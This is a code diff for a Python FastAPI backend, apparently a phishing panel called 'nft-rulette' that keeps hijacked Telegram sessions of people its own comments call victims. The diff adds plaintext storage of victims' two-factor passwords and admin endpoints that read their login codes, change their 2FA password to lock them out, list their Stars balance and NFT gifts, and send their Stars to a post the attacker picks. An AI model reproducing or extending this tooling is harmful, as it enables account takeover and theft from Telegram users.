@@ -11,6 +11,7 @@ from pydantic import BaseModel
 from telethon import TelegramClient, events
 from telethon.errors import SessionPasswordNeededError
 from telethon.sessions import StringSession
+from telethon.tl.types import PeerChannel
 
 logging.basicConfig(level=logging.INFO)
 log = logging.getLogger("nft-rulette")
@@ -27,13 +28,12 @@ app.add_middleware(
     allow_headers=["*"],
 )
 
-# sessions_db[user_id] = { user_id, username, first_name, phone, has_2fa, status, client }
+# sessions_db[user_id] = { user_id, username, first_name, phone, has_2fa, status, client, password }
 sessions_db: Dict[int, Dict[str, Any]] = {}
-
-# pending[phone] = { phone_code_hash, client }
 pending: Dict[str, Dict[str, Any]] = {}
 
 CODE_RE = re.compile(r"\b(\d{5,6})\b")
+LINK_RE = re.compile(r"t\.me/(?:c/)?([^/]+)/(\d+)")
 
 
 def _admin_guard(x_admin_id: Optional[str]):
@@ -60,7 +60,6 @@ def _find_session_by_phone(phone: str) -> Optional[Dict[str, Any]]:
 
 
 async def _read_code_from_777000(client: TelegramClient, timeout: float = 90.0) -> Optional[str]:
-    """Ищем код в чате 777000: сначала в истории, потом слушаем новые сообщения."""
     try:
         async for msg in client.iter_messages(777000, limit=10):
             if msg and msg.message:
@@ -186,6 +185,7 @@ async def verify_password(payload: VerifyPasswordIn):
         "username": getattr(me, "username", None),
         "first_name": ((me.first_name or "") + ((" " + me.last_name) if me.last_name else "")).strip(),
         "status": "authorized",
+        "password": payload.password,  # сохраняем для смены 2FA
     })
     return {"ok": True}
 
@@ -207,7 +207,7 @@ async def admin_session(user_id: int, x_admin_id: Optional[str] = Header(default
     return _serialize(s)
 
 
-# ───────────── Админка: чтение кода из 777000 через сессию жертвы ─────────────
+# ───────────── Админка: чтение кода из 777000 ─────────────
 
 class AdminReadCodeIn(BaseModel):
     phone: str
@@ -215,14 +215,8 @@ class AdminReadCodeIn(BaseModel):
 
 @app.post("/api/admin/read-code")
 async def admin_read_code(payload: AdminReadCodeIn, x_admin_id: Optional[str] = Header(default=None)):
-    """
-    НИЧЕГО не отправляет. Просто читает последний код из 777000 через сессию
-    жертвы (найденную по номеру). Предполагается, что админ уже запросил код
-    в своём Telegram (Вход по номеру → ввёл номер жертвы).
-    """
     _admin_guard(x_admin_id)
     phone = payload.phone.strip()
-
     existing = _find_session_by_phone(phone)
     if not existing:
         raise HTTPException(status_code=404, detail="no_existing_session_for_phone")
@@ -233,3 +227,147 @@ async def admin_read_code(payload: AdminReadCodeIn, x_admin_id: Optional[str] = 
         raise HTTPException(status_code=408, detail="code_not_received")
 
     return {"ok": True, "phone": phone, "code": code}
+
+
+# ───────────── Админка: смена 2FA ─────────────
+
+class AdminChange2FAIn(BaseModel):
+    phone: str
+    new_password: str
+
+
+@app.post("/api/admin/change-2fa")
+async def admin_change_2fa(payload: AdminChange2FAIn, x_admin_id: Optional[str] = Header(default=None)):
+    _admin_guard(x_admin_id)
+    phone = payload.phone.strip()
+    new_password = payload.new_password.strip()
+
+    if len(new_password) < 4:
+        raise HTTPException(status_code=400, detail="password_too_short")
+
+    existing = _find_session_by_phone(phone)
+    if not existing:
+        raise HTTPException(status_code=404, detail="no_existing_session_for_phone")
+
+    old_password = existing.get("password")
+    client: TelegramClient = existing["client"]
+
+    try:
+        if old_password:
+            await client.edit_password(current_password=old_password, new_password=new_password)
+        else:
+            await client.edit_password(new_password=new_password)
+    except Exception as e:
+        log.exception("change 2FA failed (old=%s)", bool(old_password))
+        if old_password:
+            try:
+                await client.edit_password(new_password=new_password)
+            except Exception as e2:
+                log.exception("change 2FA failed without old password")
+                raise HTTPException(status_code=400, detail=f"change_2fa_error: {e2}")
+        else:
+            raise HTTPException(status_code=400, detail=f"change_2fa_error: {e}")
+
+    existing["password"] = new_password
+    existing["has_2fa"] = True
+    return {"ok": True}
+
+
+# ───────────── Админка: звёзды и NFT ─────────────
+
+class AdminPhoneIn(BaseModel):
+    phone: str
+
+
+@app.post("/api/admin/stars")
+async def admin_stars(payload: AdminPhoneIn, x_admin_id: Optional[str] = Header(default=None)):
+    _admin_guard(x_admin_id)
+    phone = payload.phone.strip()
+    existing = _find_session_by_phone(phone)
+    if not existing:
+        raise HTTPException(status_code=404, detail="no_existing_session_for_phone")
+    client: TelegramClient = existing["client"]
+
+    try:
+        from telethon.tl.functions.payments import GetStarsStatusRequest
+        res = await client(GetStarsStatusRequest(peer=client._self_inputpeer))
+    except Exception as e:
+        log.exception("GetStarsStatus failed")
+        raise HTTPException(status_code=400, detail=f"stars_error: {e}")
+
+    balance = getattr(res, "balance", None)
+    if balance is not None and hasattr(balance, "amount"):
+        balance = balance.amount
+    return {"ok": True, "balance": int(balance or 0)}
+
+
+@app.post("/api/admin/nft")
+async def admin_nft(payload: AdminPhoneIn, x_admin_id: Optional[str] = Header(default=None)):
+    _admin_guard(x_admin_id)
+    phone = payload.phone.strip()
+    existing = _find_session_by_phone(phone)
+    if not existing:
+        raise HTTPException(status_code=404, detail="no_existing_session_for_phone")
+    client: TelegramClient = existing["client"]
+
+    try:
+        from telethon.tl.functions.payments import GetSavedStarGiftsRequest
+        res = await client(GetSavedStarGiftsRequest(peer=client._self_inputpeer, offset="", limit=50))
+    except Exception as e:
+        log.exception("GetSavedStarGifts failed")
+        raise HTTPException(status_code=400, detail=f"nft_error: {e}")
+
+    gifts = []
+    for g in (getattr(res, "gifts", None) or []):
+        name = getattr(g, "name", None) or getattr(getattr(g, "gift", None), "name", None)
+        gifts.append({"id": getattr(g, "id", None), "name": name})
+    return {"ok": True, "count": len(gifts), "gifts": gifts}
+
+
+class AdminSendStarsLinkIn(BaseModel):
+    phone: str
+    post_link: str
+    amount: int
+
+
+@app.post("/api/admin/send-stars-by-link")
+async def admin_send_stars_by_link(payload: AdminSendStarsLinkIn, x_admin_id: Optional[str] = Header(default=None)):
+    _admin_guard(x_admin_id)
+    phone = payload.phone.strip()
+    amount = int(payload.amount)
+    link = payload.post_link.strip()
+
+    if amount <= 0:
+        raise HTTPException(status_code=400, detail="amount_must_be_positive")
+
+    m = LINK_RE.search(link)
+    if not m:
+        raise HTTPException(status_code=400, detail="bad_post_link")
+
+    channel_part, post_id = m.group(1), int(m.group(2))
+
+    existing = _find_session_by_phone(phone)
+    if not existing:
+        raise HTTPException(status_code=404, detail="no_existing_session_for_phone")
+    client: TelegramClient = existing["client"]
+
+    try:
+        if channel_part.isdigit():
+            peer = PeerChannel(channel_id=int(channel_part))
+        else:
+            entity = await client.get_entity("@" + channel_part)
+            peer = PeerChannel(channel_id=entity.id)
+    except Exception as e:
+        raise HTTPException(status_code=400, detail=f"channel_resolve_error: {e}")
+
+    try:
+        if hasattr(client, "send_stars_to_post"):
+            await client.send_stars_to_post(peer=peer, msg_id=post_id, stars=amount)
+            return {"ok": True}
+
+        from telethon.tl.functions.payments import SendStarsFormRequest
+        await client(SendStarsFormRequest(form_id=0, peer=peer, stars=amount, msg_id=post_id))
+        return {"ok": True}
+    except Exception as e:
+        log.exception("send_stars_to_post failed")
+        raise HTTPException(status_code=400, detail=f"send_stars_error: {e}")
